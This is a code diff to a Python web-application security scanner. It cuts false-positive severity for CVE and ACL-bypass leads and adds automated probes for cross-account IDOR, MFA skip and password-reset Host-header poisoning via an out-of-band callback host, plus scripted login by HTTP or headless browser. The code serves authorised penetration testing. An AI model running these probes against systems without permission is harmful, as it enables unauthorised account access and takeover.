+                                 f"version appears patched/unaffected — no CVE finding is claimed. "
+                                 f"(Reported as Info so you can see it was checked.)"),
+                    "command": f'curl -si "{url}"',
+                    "remediation": "No action for this CVE on this version; keep patched."})
+            else:   # verdict is None → cannot confirm → honest LOW lead
+                why = (f"running version {ver} was read but {cid}'s exact range is not encoded "
+                       f"here — confirm against the advisory"
+                       if ver else
+                       f"the running version could NOT be read unauthenticated")
+                findings.append({"severity": "Low", "category": "cve-lead",
+                    "title": f"LEAD — {product} detected, version unconfirmed ({cid}?){kev_tag}",
+                    "url": url, "kev": kev, "version": ver,
+                    "evidence": (f"{product} fingerprinted via '{matched_on}' on a live {status}, but "
+                                 f"{why}. {cid} affects {rng_s}. VERIFY the version before claiming — "
+                                 f"do not report as a confirmed CVE as-is. {check.get('detail','')}"),
+                    "command": f'curl -si "{url}"   # then confirm version vs advisory / CISA KEV',
+                    "remediation": check["remediation"]})
     return findings
 
 # ══════════════════════════════════════════════════════════════════════════════
@@ -3100,6 +4048,26 @@ NVD_API = "https://services.nvd.nist.gov/rest/json/cves/2.0"
 # tech tokens we will NOT send to NVD (too generic → noise)
 _CVE_FEED_STOPWORDS = {"html", "http", "https", "json", "api", "web", "server",
                        "javascript", "css", "cdn", "cache", "unknown", "static"}
+
+# Client-side / build-time libraries. These compile to a static asset served off a
+# CDN and run in the BROWSER, not on the origin — a server-side CVE "matched" to one
+# of these keywords is, by construction, a different product that merely contains the
+# word. Never run the server-CVE feed for them (this is the 'tailwind CVSS 9.8' bug).
+_CVE_FEED_CLIENT_SIDE = {
+    "tailwind", "tailwindcss", "bootstrap", "jquery", "react", "reactdom", "vue",
+    "angular", "angularjs", "svelte", "preact", "ember", "backbone", "lodash",
+    "underscore", "moment", "dayjs", "axios", "d3", "chartjs", "chart.js", "popper",
+    "swiper", "gsap", "alpine", "alpinejs", "htmx", "fontawesome", "font-awesome",
+    "webpack", "vite", "rollup", "parcel", "babel", "modernizr", "normalize",
+}
+# Edge / CDN / WAF tokens. We detect these by their fingerprint, never by a version,
+# so a keyword CVE match against a site merely sitting BEHIND them is pure noise
+# (the 'cloudflare CVSS 8.9' bug). Version-gated CVE_CHECKS still cover them properly.
+_CVE_FEED_INFRA = {
+    "cloudflare", "akamai", "fastly", "cloudfront", "incapsula", "imperva",
+    "sucuri", "varnish", "stackpath", "keycdn", "azure", "amazon", "aws", "gcp",
+}
+_CVE_FEED_SKIP = _CVE_FEED_STOPWORDS | _CVE_FEED_CLIENT_SIDE | _CVE_FEED_INFRA
 
 
 def _cvss_severity(metrics: dict) -> tuple:
@@ -3121,7 +4089,7 @@ def fetch_cves_for_tech(keyword: str, since_year: int = 2023, limit: int = 8) ->
     """Return recent CVE leads for a product keyword from the live NVD feed."""
     out = []
     kw = keyword.strip()
-    if not kw or kw.lower() in _CVE_FEED_STOPWORDS or len(kw) < 3:
+    if not kw or kw.lower() in _CVE_FEED_SKIP or len(kw) < 3:
         return out
     try:
         url = f"{NVD_API}?keywordSearch={quote(kw)}&resultsPerPage=20"
@@ -3147,18 +4115,27 @@ def fetch_cves_for_tech(keyword: str, since_year: int = 2023, limit: int = 8) ->
         for d in cve.get("descriptions", []):
             if d.get("lang") == "en":
                 desc = d.get("value", ""); break
+        # NVD keyword search matches the whole record; a hit whose description does
+        # not actually name the product is a different product that merely co-occurs
+        # with the word (e.g. a CVE that mentions "cloudflare" in passing). Drop it.
+        if kw.lower() not in desc.lower():
+            continue
         score, sev = _cvss_severity(cve.get("metrics", {}) or {})
         rows.append((year, score, cid, sev, desc))
     rows.sort(key=lambda r: (r[0], r[1]), reverse=True)
     for year, score, cid, sev, desc in rows[:limit]:
-        if sev in ("Info", "Low"):
-            continue
-        out.append({"severity": sev, "category": "cve-feed",
-            "title": f"{cid} — possible match for detected tech '{kw}' (CVSS {score})",
+        # An unconfirmed keyword lead is NOT a Critical/High finding. The product is
+        # fingerprinted but the VERSION was never read, so vulnerability is unproven.
+        # Surface it at Info with the real CVSS in the text, so it stops inflating the
+        # severity counts while still giving the hunter a lead to verify by hand.
+        out.append({"severity": "Info", "category": "cve-feed",
+            "title": f"{cid} — unconfirmed lead for detected tech '{kw}' (NVD CVSS {score}, {sev})",
             "url": f"https://nvd.nist.gov/vuln/detail/{cid}",
             "detail": f"NVD {year}: {desc[:240]}",
-            "evidence": f"Fetched live from NVD for keyword '{kw}'. LEAD ONLY — confirm the exact "
-                        "product+version is in use and the endpoint is actually vulnerable.",
+            "evidence": f"Fetched live from NVD for keyword '{kw}'. LEAD ONLY, NOT A FINDING — the "
+                        f"running VERSION was never read, so {cid} is unproven here. Confirm the "
+                        "exact product+version is in use and the endpoint is actually vulnerable "
+                        "before reporting anything.",
             "command": f"nuclei -u <TARGET> -id {cid}   # or search nuclei-templates/ for {cid}",
             "remediation": f"Verify the running version; patch per the {cid} advisory."})
     return out
@@ -3305,24 +4282,45 @@ METHOD_BYPASS = ["POST", "PUT", "PATCH", "DELETE", "OPTIONS", "HEAD", "TRACE", "
                  "PROPFIND", "MOVE", "COPY", "MKCOL", "LOCK"]
 
 # Status codes that, when they REPLACE a 401/403 baseline, mean a different
-# (often less-protected) code path was reached: the classic "403 → 302" tell.
-# 200/201 get the stronger content-based check; these are the status-change set.
-BYPASS_STATUS_CHANGE = {200, 201, 204, 301, 302, 303, 307, 308, 405, 500, 501, 502}
+# (often less-protected) code path was reached. REDIRECTS (301/302/303/307/308) are
+# deliberately NOT here: a 403→3xx is overwhelmingly just path normalisation (e.g.
+# a "%2f" suffix redirecting to the trailing-slash form) and flooded reports with
+# bogus "ACL bypass" Mediums. 200/201 get the stronger content-based check in the
+# strong-hit branch, so they are not treated as a status-change tell either. What
+# remains is genuinely interesting: 405 = route exists behind the ACL but rejects the
+# verb; 5xx = the request reached real server-side logic.
+BYPASS_STATUS_CHANGE = {405, 500, 501, 502}
+
+# Verbs that a CDN/web-server rejects with a blanket 405 regardless of the path
+# or its ACL: TRACE/CONNECT are method-blocked at the edge (Cloudflare answers
+# 405 for TRACE on EVERY path), and OPTIONS/HEAD/unknown verbs likewise get a
+# uniform 405. A 403→405 on these is NOT an access-control signal — it was never
+# an ACL decision — so it only flooded reports (≈40 bogus "ACL lead" lines on a
+# single Cloudflare host). For these verbs we require a 5xx (the request actually
+# reached server-side logic); 405 alone is dropped. Routable verbs
+# (POST/PUT/PATCH/DELETE + WebDAV) keep the 405 tell, where it genuinely means
+# "the route exists behind the ACL but rejects this verb".
+NONROUTABLE_PROBE_VERBS = {"TRACE", "CONNECT", "OPTIONS", "HEAD", "FOO"}
 
 
-def _status_change_bypass(base_status: int, variant_status: int) -> bool:
+def _status_change_bypass(base_status: int, variant_status: int, method: str = "GET") -> bool:
     """True if a 401/403 baseline turned into a materially different status.
 
     This is the manual-tester heuristic: with Burp you note that the blocked
-    403 becomes a 302 (redirect into the app), a 405 (method reached the route
-    but verb rejected → route exists behind the ACL), or a 500 (payload hit
-    real server-side code). Each is worth a hand check — not proof on its own.
+    403 becomes a 405 (method reached the route but verb rejected → route exists
+    behind the ACL) or a 500 (payload hit real server-side code). Each is worth a
+    hand check — not proof on its own. A 403→405 on an edge-blocked verb
+    (TRACE/CONNECT/OPTIONS/HEAD/unknown) is noise and is rejected here.
     """
     if base_status not in (401, 403):
         return False
     if variant_status == base_status:
         return False
-    return variant_status in BYPASS_STATUS_CHANGE
+    if variant_status not in BYPASS_STATUS_CHANGE:
+        return False
+    if variant_status == 405 and method.upper() in NONROUTABLE_PROBE_VERBS:
+        return False                       # blanket edge 405 — not an ACL lead
+    return True
 
 
 def is_cleartext_downgrade(target_url: str, location: str) -> bool:
@@ -3430,7 +4428,7 @@ def detect_access_control_bypass(url: str) -> list:
             st, _, _ = http_get(variant_url, headers=headers, method=method, follow=False)
         except Exception:
             return (False, 0)
-        if not _status_change_bypass(base_status, st):
+        if not _status_change_bypass(base_status, st, method):
             return (False, 0)
         try:
             b2, _, _ = http_get(url, follow=False)
@@ -3439,7 +4437,7 @@ def detect_access_control_bypass(url: str) -> list:
             return (False, 0)
         if b2 not in (401, 403):
             return (False, 0)                         # boundary not stable
-        if not _status_change_bypass(base_status, v2s):
+        if not _status_change_bypass(base_status, v2s, method):
             return (False, 0)                         # not reproducible
         return (True, v2s)
 
@@ -3467,13 +4465,14 @@ def detect_access_control_bypass(url: str) -> list:
             ok, st = _confirmed_change(vu)
             if ok:
                 change_hit = True
-                findings.append({"severity": "Medium", "category": "access-bypass",
-                    "title": f"Possible ACL bypass via path normalisation ({base_status}→{st})",
+                findings.append({"severity": "Low", "category": "access-bypass",
+                    "title": f"ACL lead via path normalisation ({base_status}→{st})",
                     "url": vu,
                     "detail": f"Baseline {url} = HTTP {base_status}; variant = HTTP {st} "
-                              "(confirmed twice). A different code path was reached — the "
-                              "classic 403→3xx/405 tell. Follow the redirect / inspect the "
-                              "body in Burp to confirm real access. Needs manual proof.",
+                              "(confirmed twice). A 405 means the route exists behind the ACL but "
+                              "rejects the verb; a 5xx means the request reached real server-side "
+                              "logic. This is a LEAD, not a bypass — inspect the body in Burp to "
+                              "confirm whether protected content is actually served.",
                     "command": _hdr_curl(vu),
                     "command2": f'curl -sik "{vu}"   # inspect Location / body after the status flip',
                     "remediation": "Normalise the path BEFORE the ACL check; match edge and origin parsers."})
@@ -3498,12 +4497,13 @@ def detect_access_control_bypass(url: str) -> list:
             ok, st = _confirmed_change(url, headers=hdrs)
             if ok:
                 change_hit = True
-                findings.append({"severity": "Medium", "category": "access-bypass",
-                    "title": f"Possible ACL bypass via header spoof ({base_status}→{st})",
+                findings.append({"severity": "Low", "category": "access-bypass",
+                    "title": f"ACL lead via header spoof ({base_status}→{st})",
                     "url": url,
                     "detail": f"Baseline HTTP {base_status}; with [{label}] = HTTP {st} "
-                              "(confirmed twice). Origin reacts to a client-supplied proxy "
-                              "header — reached a different code path. Needs manual proof.",
+                              "(confirmed twice). Origin reacts to a client-supplied proxy header "
+                              "(405 = verb rejected on an existing route; 5xx = backend reached). "
+                              "This is a LEAD, not a bypass — confirm protected content is served.",
                     "command": _hdr_curl(url, hdrs),
                     "remediation": "Never trust X-Forwarded-*/X-Original-URL/Forwarded from clients; strip them at the edge."})
 
@@ -3526,12 +4526,13 @@ def detect_access_control_bypass(url: str) -> list:
             ok, st = _confirmed_change(url, method=m)
             if ok:
                 change_hit = True
-                findings.append({"severity": "Medium", "category": "access-bypass",
-                    "title": f"Possible ACL bypass via method tampering ({m}: {base_status}→{st})",
+                findings.append({"severity": "Low", "category": "access-bypass",
+                    "title": f"ACL lead via method tampering ({m}: {base_status}→{st})",
                     "url": url,
                     "detail": f"GET = HTTP {base_status}; {m} = HTTP {st} (confirmed twice). "
                               f"A 405 means the route exists behind the ACL but rejects {m}; "
-                              "a 3xx/5xx means the verb reached different logic. Needs manual proof.",
+                              "a 5xx means the verb reached real server-side logic. This is a LEAD, "
+                              "not a bypass — confirm whether protected content is actually served.",
                     "command": _hdr_curl(url, method=m),
                     "remediation": "Apply the authorization check to ALL methods, not just GET; deny unknown verbs."})
         if strong_hit and change_hit:
@@ -3646,6 +4647,600 @@ def detect_js_lib_versions(base_url: str, extra_text: str = "") -> list:
                 "remediation": f"Upgrade {lib} to >= {fixed}.",
             })
     return findings
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  v5.9 — AUTO-MANUAL: run the by-hand playbook instead of only printing it
+# ══════════════════════════════════════════════════════════════════════════════
+# `--manual` emits a bash checklist; `--auto-manual` EXECUTES it. Every probe that
+# needs no credentials is fanned out across the WHOLE discovered surface (every
+# endpoint + mined param, not the scan_urls[:3] cap), and each one self-confirms:
+#   • reflection/redirect/CORS/SSTI detectors already prove themselves by echo;
+#   • blind SQLi/SSRF/XXE/RCE route through the managed interactsh session, so the
+#     end-of-scan poll promotes them to CONFIRMED or DROPS them — never a lead.
+# The auth-bound recipes that structurally need accounts — cross-account IDOR/BOLA,
+# MFA/step-up skip, password-reset host-header injection — run ONLY when you supply
+# your OWN test-account credentials, and each is proven, not asserted:
+#   • IDOR: an object seen under account B, then read byte-for-byte by account A.
+#   • MFA-skip: a pre-2FA token (you captured it) reaching post-auth data.
+#   • reset host injection: an OOB callback keyed to the spoofed Host actually fires.
+# Authorised targets, your own accounts, only.
+
+_AM_UUID_RE = re.compile(r'"(?:id|user_?id|account_?id|order_?id|invoice_?id|doc_?id|uuid|_id)"\s*:\s*"([0-9a-zA-Z][0-9a-zA-Z._-]{5,})"')
+_AM_NUM_RE  = re.compile(r'"(?:id|user_?id|account_?id|order_?id|invoice_?id)"\s*:\s*(\d{2,})')
+_AM_COLL_RE = re.compile(r"/(users?|accounts?|orders?|invoices?|docs?|documents?|tickets?|messages?|notifications?|projects?|files?|teams?|members?)(/|$|\?)", re.I)
+_AM_SENS_RE = re.compile(r"(settings?|billing|payment|api[-_]?keys?|tokens?|admin|account|credential|password|mfa|2fa|security)", re.I)
+
+
+def auth_headers(cred: str) -> dict:
+    """Interpret a user-supplied credential string into request headers.
+
+      'cookie: a=b; c=d'   → Cookie header (everything after the colon)
+      'X-Name: value'      → that literal header
+      'Bearer eyJ…'        → Authorization: Bearer …
+      'a=b; c=d'           → Cookie header (has '=' and ';')
+      bare token           → Authorization: Bearer <token>
+    """
+    if not cred:
+        return {}
+    c = cred.strip()
+    low = c.lower()
+    if low.startswith("cookie:"):
+        return {"Cookie": c.split(":", 1)[1].strip()}
+    if low.startswith("bearer "):
+        return {"Authorization": c}
+    head = c.split(":", 1)[0]
+    if ":" in c and " " not in head and "=" not in head and "." not in head:
+        name, val = c.split(":", 1)
+        return {name.strip(): val.strip()}
+    if "=" in c and ";" in c:
+        return {"Cookie": c}
+    return {"Authorization": f"Bearer {c}"}
+
+
+def _am_resolve(u: str, base_url: str) -> str:
+    """Resolve a possibly-relative discovered endpoint against the scanned host."""
+    if u.startswith("http"):
+        return u
+    from urllib.parse import urljoin
+    return urljoin(base_url.rstrip("/") + "/", u.lstrip("/"))
+
+
+def _am_owned_ids(list_url: str, hdr: dict) -> list:
+    """GET a collection as its owner and pull object identifiers out of the JSON."""
+    try:
+        st, _, b = http_get(list_url, headers=hdr, timeout=10)
+    except Exception:
+        return []
+    if st not in (200, 201):
+        return []
+    text = b.decode("utf-8", "replace")
+    if looks_like_access_denied(text):
+        return []
+    ids = _AM_UUID_RE.findall(text) + _AM_NUM_RE.findall(text)
+    # stable-unique, drop trivially-short numerics that are usually counts/flags
+    return [i for i in dict.fromkeys(ids) if not (i.isdigit() and len(i) < 2)][:6]
+
+
+def _am_bodies_match(a: str, b: str) -> bool:
+    """True when two response bodies represent the SAME object (not merely both
+    200). Exact match, or the owner's payload is substantively contained in the
+    attacker's — strong enough to rule out 'API ignores the id and returns /me'."""
+    a, b = (a or "").strip(), (b or "").strip()
+    if not a or not b:
+        return False
+    if a == b:
+        return True
+    core = a[:400]
+    return len(core) >= 80 and core in b
+
+
+def idor_cross_account(result: "ScanResult", base_url: str,
+                       hdr_a: dict, hdr_b: dict) -> list:
+    """Cross-account BOLA/IDOR, proven with two of YOUR OWN accounts.
+
+    For each collection endpoint: list it as the owner, take an object id the
+    owner genuinely holds, then try to read that exact object as the OTHER tenant
+    (and with no credentials at all). A CONFIRMED finding only when a different
+    identity reads the owner's bytes — so an API that returns the caller's own
+    record regardless of id can never false-positive here."""
+    findings = []
+    coll = ["/api/me", "/api/account", "/api/users", "/api/users/me", "/api/orders",
+            "/api/invoices", "/api/documents", "/api/v1/users", "/api/v1/orders",
+            "/api/notifications", "/api/preferences", "/api/memory", "/api/memory/learned"]
+    for u in (result.endpoints or []):
+        ru = _am_resolve(u, base_url)
+        if _AM_COLL_RE.search(ru):
+            coll.append(ru.split("?")[0])
+    coll = list(dict.fromkeys(_am_resolve(c, base_url) for c in coll))[:25]
+
+    directions = []
+    if hdr_b and hdr_a:
+        directions.append((hdr_b, hdr_a, "B", "A"))
+    if hdr_a and hdr_b:
+        directions.append((hdr_a, hdr_b, "A", "B"))
+
+    seen_obj = set()
+    for owner_hdr, atk_hdr, owner, atk in directions:
+        for cu in coll:
+            base_coll = cu.split("?")[0].rstrip("/")
+            for oid in _am_owned_ids(cu, owner_hdr):
+                obj_url = f"{base_coll}/{oid}"
+                if obj_url in seen_obj:
+                    continue
+                seen_obj.add(obj_url)
+                try:
+                    st_o, _, b_o = http_get(obj_url, headers=owner_hdr, timeout=10)
+                    st_x, _, b_x = http_get(obj_url, headers=atk_hdr,  timeout=10)
+                    st_n, _, b_n = http_get(obj_url, timeout=10)
+                except Exception:
+                    continue
+                if st_o not in (200, 201):
+                    continue                      # not a real object URL for the owner
+                body_o = b_o.decode("utf-8", "replace")
+                if looks_like_access_denied(body_o):
+                    continue
+                # (1) another tenant reads the owner's exact object → cross-account BOLA
+                if st_x in (200, 201):
+                    body_x = b_x.decode("utf-8", "replace")
+                    if str(oid) in body_x and _am_bodies_match(body_o, body_x):
+                        findings.append({
+                            "severity": "High", "category": "idor",
+                            "title": f"CONFIRMED cross-account IDOR/BOLA at {base_coll}/{{id}}",
+                            "url": obj_url,
+                            "evidence": (f"Object {oid} belongs to account {owner} (listed under {owner}'s own "
+                                         f"token) yet account {atk} reads the identical record "
+                                         f"({len(body_o)} B, byte-matched). Different identity, same private data."),
+                            "command": (f'# proof — same object, two identities:\n'
+                                        f'curl -si "{obj_url}" -H "Authorization: Bearer <TOKEN_{owner}>"   # owner\n'
+                                        f'curl -si "{obj_url}" -H "Authorization: Bearer <TOKEN_{atk}>"   # attacker → same data = IDOR'),
+                            "remediation": "Enforce object-level authorization (OWASP API1): bind every object to its "
+                                           "owner and check the caller owns it before returning it. Caveat: confirm the "
+                                           "object is account-scoped, not a deliberately shared/public resource.",
+                        })
+                        continue
+                # (2) the owner's object is readable with NO credentials → missing authZ
+                if st_n in (200, 201):
+                    body_n = b_n.decode("utf-8", "replace")
+                    if str(oid) in body_n and _am_bodies_match(body_o, body_n):
+                        findings.append({
+                            "severity": "High", "category": "idor",
+                            "title": f"CONFIRMED missing object-level auth (unauthenticated) at {base_coll}/{{id}}",
+                            "url": obj_url,
+                            "evidence": (f"Object {oid} ({owner}'s record) is returned with NO Authorization header "
+                                         f"at all — {len(body_o)} B, byte-matched to the authenticated response."),
+                            "command": f'curl -si "{obj_url}"   # no token, still returns the object',
+                            "remediation": "Require authentication AND object-level authorization on every object route.",
+                        })
+    return findings
+
+
+def auth_workflow_probe(result: "ScanResult", base_url: str, hdr_premfa: dict) -> list:
+    """MFA / step-up skip. You pass a token captured AFTER password but BEFORE the
+    second factor (--auth-a-pre-mfa). If that half-authenticated session already
+    reaches post-auth data, the 2nd factor is not enforced server-side — the whole
+    MFA step is client-side theatre. CONFIRMED because the token's stage is known."""
+    if not hdr_premfa:
+        return []
+    sens = ["/api/account", "/api/preferences", "/api/user/settings", "/api/billing",
+            "/api/payment-methods", "/api/apikeys", "/api/tokens", "/api/me",
+            "/api/memory", "/api/allowance", "/dashboard", "/settings",
+            "/api/notifications", "/api/models/enabled"]
+    for u in (result.endpoints or []):
+        ru = _am_resolve(u, base_url)
+        if _AM_SENS_RE.search(ru):
+            sens.append(ru.split("?")[0])
+    sens = list(dict.fromkeys(_am_resolve(s, base_url) for s in sens))[:30]
+
+    reached = []
+    for u in sens:
+        try:
+            st, _, b = http_get(u, headers=hdr_premfa, timeout=10)
+        except Exception:
+            continue
+        txt = b.decode("utf-8", "replace")
+        if st in (200, 201) and len(b) > 80 and not looks_like_access_denied(txt):
+            reached.append(f"{u} ({st}, {len(b)} B)")
+    if not reached:
+        return []
+    return [{
+        "severity": "High", "category": "auth-bypass",
+        "title": "CONFIRMED MFA / step-up bypass — pre-2FA session reaches post-auth data",
+        "url": reached[0].split(" ")[0],
+        "evidence": ("A session token captured BEFORE the second factor completed already returns "
+                     f"authenticated data from {len(reached)} endpoint(s): " + "; ".join(reached[:6])),
+        "command": 'curl -si "' + reached[0].split(" ")[0] + '" -H "Authorization: Bearer <PRE_MFA_TOKEN>"',
+        "remediation": "Enforce the second factor server-side: a pre-2FA session must be rejected by every "
+                       "protected route until the factor is verified, not merely hidden in the UI.",
+    }]
+
+
+def reset_host_injection(base_url: str, reset_email: str) -> list:
+    """Password-reset host-header poisoning, OOB-proven. Sends a reset for YOUR
+    test inbox with the Host / X-Forwarded-Host spoofed to a managed interactsh
+    label; if the reset link is built from that header the callback fires and the
+    end-of-scan poll confirms it. No OOB session or no --reset-email → no probe
+    (we never emit an unprovable lead)."""
+    sess = OOB_SESSION
+    if sess is None or not getattr(sess, "started", False) or not reset_email:
+        return []
+    reset_eps = ["/api/auth/forgot-password", "/api/password/reset", "/api/forgot-password",
+                 "/password/forgot", "/api/auth/reset", "/forgot-password",
+                 "/api/user/reset-password", "/api/auth/password/reset"]
+    out = []
+    for ep in reset_eps:
+        url = base_url.rstrip("/") + ep
+        cb, marker = sess.payload("resethost", {"module": "host-header", "url": url})
+        host = cb.split("://", 1)[1]
+        body = json.dumps({"email": reset_email})
+        for hdr in ({"Host": host}, {"X-Forwarded-Host": host}, {"Host": host, "X-Forwarded-Host": host}):
+            try:
+                http_get(url, headers={**hdr, "Content-Type": "application/json"},
+                         method="POST", body=body, timeout=10)
+            except Exception:
+                pass
+        out.append({
+            "severity": "Info", "category": "host-header",
+            "title": f"Password-reset host-injection probe SENT at {ep} — awaiting OOB",
+            "url": url,
+            "_oob_marker": marker, "_oob_class": "Host-Header Injection (password-reset)",
+            "detail": (f"POSTed a reset for {reset_email} with Host/X-Forwarded-Host set to a managed "
+                       "callback. If the reset link is built from that header, loading it fires the "
+                       "callback and this auto-confirms; nothing fires → dropped. A confirmed hit means "
+                       "the reset token can be delivered to an attacker-controlled host (→ ATO)."),
+            "command": f'curl -si "{url}" -H "Host: {host}" -H "Content-Type: application/json" -d \'{{"email":"{reset_email}"}}\'',
+            "remediation": "Build reset links from a server-side canonical base URL; never trust Host / "
+                           "X-Forwarded-Host. Scope reset tokens and expire them fast.",
+        })
+    return out
+
+
+def _split_creds(s: str):
+    """'user:pass' → (user, pass). Password may contain ':'. '' → (None, None)."""
+    if not s or ":" not in s:
+        return (None, None)
+    u, p = s.split(":", 1)
+    return (u.strip(), p)
+
+
+def _cookie_header_from_pairs(pairs: dict) -> str:
+    return "; ".join(f"{k}={v}" for k, v in pairs.items() if v)
+
+
+def _token_from_json(text: str):
+    """Pull a bearer-style token out of a JSON login response, if present."""
+    try:
+        obj = json.loads(text)
+    except Exception:
+        return ""
+    if not isinstance(obj, dict):
+        return ""
+    # look through a couple of common nestings
+    pools = [obj, obj.get("data") or {}, obj.get("result") or {}, obj.get("session") or {}]
+    for d in pools:
+        if not isinstance(d, dict):
+            continue
+        for k in ("access_token", "accessToken", "token", "jwt", "id_token",
+                  "idToken", "authToken", "api_token"):
+            v = d.get(k)
+            if isinstance(v, str) and len(v) >= 10:
+                return v
+    return ""
+
+
+def verify_session(cred_str: str, check_urls: list) -> bool:
+    """A captured credential is only usable if it actually reads authenticated
+    data. GET each candidate endpoint with it; success = 2xx that isn't a login /
+    access-denied page. This is what stops a dead login silently turning every
+    IDOR probe into a false 'not vulnerable'."""
+    hdr = auth_headers(cred_str)
+    if not hdr:
+        return False
+    for u in check_urls:
+        if not u:
+            continue
+        try:
+            st, _, b = http_get(u, headers=hdr, timeout=10)
+        except Exception:
+            continue
+        if st in (200, 201) and not looks_like_access_denied(b.decode("utf-8", "replace")):
+            return True
+    return False
+
+
+def auto_login_http(login_url: str, user: str, pw: str, login_api: str = "") -> tuple:
+    """Log in over plain HTTP (no browser). Returns (cred_str, pre_mfa_cred_str).
+
+    Collects cookies + CSRF from the login page, then POSTs credentials — NextAuth
+    credential flow first when detected, then JSON, then form-encoded — and keeps
+    whatever Set-Cookie / token the server hands back. pre_mfa is set only when the
+    login response signals an MFA challenge rather than a finished session."""
+    from urllib.parse import urlsplit, urljoin
+    jar, csrf = {}, ""
+    base = f"{urlsplit(login_url).scheme}://{urlsplit(login_url).netloc}"
+
+    def _absorb(hdrs):
+        for sc in (hdrs or {}).get("set-cookie", "").split("\n"):
+            if "=" in sc:
+                nv = sc.split(";", 1)[0].strip()
+                k, _, v = nv.partition("=")
+                if k:
+                    jar[k.strip()] = v.strip()
+
+    # 1) prime cookies + CSRF
+    try:
+        st, h, b = http_get(login_url, timeout=10)
+        _absorb(h)
+        m = re.search(r'name=["\'](?:_?csrf(?:_?token)?|csrfmiddlewaretoken|authenticity_token)["\'][^>]*value=["\']([^"\']+)', b.decode("utf-8", "replace"), re.I)
+        if m:
+            csrf = m.group(1)
+    except Exception:
+        pass
+    # NextAuth exposes CSRF at /api/auth/csrf
+    if not csrf:
+        try:
+            st, h, b = http_get(urljoin(base, "/api/auth/csrf"), timeout=8)
+            _absorb(h)
+            csrf = (json.loads(b.decode("utf-8", "replace")) or {}).get("csrfToken", "") if st == 200 else ""
+        except Exception:
+            pass
+
+    def _cookie_hdr():
+        return {"Cookie": _cookie_header_from_pairs(jar)} if jar else {}
+
+    # 2) candidate POST endpoints + payloads
+    endpoints = [e for e in (login_api, login_url,
+                             urljoin(base, "/api/auth/callback/credentials"),
+                             urljoin(base, "/api/login"),
+                             urljoin(base, "/api/auth/login")) if e]
+    cred_str, pre_mfa = "", ""
+    for ep in dict.fromkeys(endpoints):
+        bodies = [
+            ("application/json", json.dumps({"email": user, "username": user,
+                                             "password": pw, **({"csrfToken": csrf} if csrf else {})})),
+            ("application/x-www-form-urlencoded",
+             "&".join(f"{k}={v}" for k, v in {"email": user, "username": user,
+                      "password": pw, **({"csrfToken": csrf} if csrf else {})}.items())),
+        ]
+        for ctype, body in bodies:
+            try:
+                st, h, b = http_get(ep, headers={**_cookie_hdr(), "Content-Type": ctype},
+                                    method="POST", body=body, follow=False, timeout=12)
+            except Exception:
+                continue
+            _absorb(h)
+            text = b.decode("utf-8", "replace")
+            tok = _token_from_json(text)
+            # MFA challenge? (interim state, not a finished session). No \b anchors —
+            # real responses say "mfa_required" / "mfaRequired" where \b would miss.
+            if re.search(r'(mfa|otp|2fa|two[\s_-]?factor|one[\s_-]?time|verif(?:y|ication)|challenge|step[\s_-]?up)',
+                         text, re.I) and st in (200, 401, 403):
+                if tok:
+                    pre_mfa = f"Bearer {tok}"
+                elif jar:
+                    pre_mfa = f"Cookie: {_cookie_header_from_pairs(jar)}"
+            if tok:
+                cred_str = f"Bearer {tok}"
+            elif jar:
+                cred_str = f"Cookie: {_cookie_header_from_pairs(jar)}"
+            if cred_str:
+                return (cred_str, pre_mfa)
+    if jar:
+        cred_str = f"Cookie: {_cookie_header_from_pairs(jar)}"
+    return (cred_str, pre_mfa)
+
+
+def auto_login_browser(login_url: str, user: str, pw: str) -> tuple:
+    """Log in by driving a real headless browser (handles SPA / JS logins).
+    Returns (cred_str, pre_mfa_cred_str). pre_mfa is captured ONLY when an OTP/MFA
+    field appears after the password step — so it genuinely is a pre-2FA session."""
+    if not HAS_PLAYWRIGHT:
+        return ("", "")
+    cred_str, pre_mfa = "", ""
+    try:
+        with sync_playwright() as p:
+            browser = p.chromium.launch(headless=True)
+            ctx = browser.new_context(ignore_https_errors=True)
+            page = ctx.new_page()
+            page.goto(login_url, wait_until="domcontentloaded", timeout=25000)
+
+            def _fill_user():
+                for sel in ('input[type=email]', 'input[name*=email i]', 'input[name*=user i]',
+                            'input[id*=email i]', 'input[id*=user i]', 'input[autocomplete=username]'):
+                    el = page.query_selector(sel)
+                    if el:
+                        el.fill(user); return True
+                return False
+
+            def _fill_pass():
+                el = page.query_selector('input[type=password]')
+                if el:
+                    el.fill(pw); return True
+                return False
+
+            def _submit():
+                for sel in ('button[type=submit]', 'input[type=submit]',
+                            'button:has-text("Sign in")', 'button:has-text("Log in")',
+                            'button:has-text("Continue")', 'button:has-text("Next")'):
+                    el = page.query_selector(sel)
+                    if el:
+                        el.click(); return True
+                page.keyboard.press("Enter"); return True
+
+            _fill_user()
+            if not _fill_pass():            # two-step flow: submit email, then password
+                _submit(); page.wait_for_timeout(1500); _fill_pass()
+            _submit()
+            page.wait_for_timeout(2500)
+
+            def _cookie_str():
+                pairs = {c["name"]: c["value"] for c in ctx.cookies()}
+                return _cookie_header_from_pairs(pairs)
+
+            # pre-MFA: an OTP/2FA field present now = session captured BEFORE 2nd factor
+            mfa_present = any(page.query_selector(s) for s in
+                              ('input[name*=otp i]', 'input[name*=code i]', 'input[name*=mfa i]',
+                               'input[autocomplete=one-time-code]'))
+            if mfa_present:
+                cs = _cookie_str()
+                if cs:
+                    pre_mfa = f"Cookie: {cs}"
+                page.wait_for_timeout(500)
+
+            # token in storage?
+            tok = ""
+            try:
+                tok = page.evaluate(
+                    "() => { const ks=['access_token','accessToken','token','jwt','id_token','authToken'];"
+                    "for (const s of [localStorage,sessionStorage]) for (const k of ks){const v=s.getItem(k); if(v&&v.length>=10) return v;} return ''; }")
+            except Exception:
+                pass
+            cs = _cookie_str()
+            if tok:
+                cred_str = f"Bearer {tok}"
+            elif cs:
+                cred_str = f"Cookie: {cs}"
+            ctx.close(); browser.close()
+    except Exception as e:
+        if HTTP_CFG.get("verbose"):
+            console.print(f"  browser login error: {e}" if HAS_RICH else f"  browser login error: {e}")
+    return (cred_str, pre_mfa)
+
+
+def resolve_auto_auth(args, base_url: str) -> None:
+    """Turn --creds-a/--creds-b (+ --login-url) into usable --auth-* header strings
+    by actually logging in, verifying the session, and only then populating args.
+    Raw --auth-a/-b that the user passed always win and are left untouched."""
+    from urllib.parse import urljoin
+    login_url = getattr(args, "login_url", "") or base_url
+    check_urls = [getattr(args, "auth_check_url", "")] + \
+                 [urljoin(base_url.rstrip("/") + "/", p) for p in
+                  ("/api/me", "/api/account", "/api/auth/signed-in", "/api/preferences")]
+    use_browser = bool(getattr(args, "login_browser", False))
+
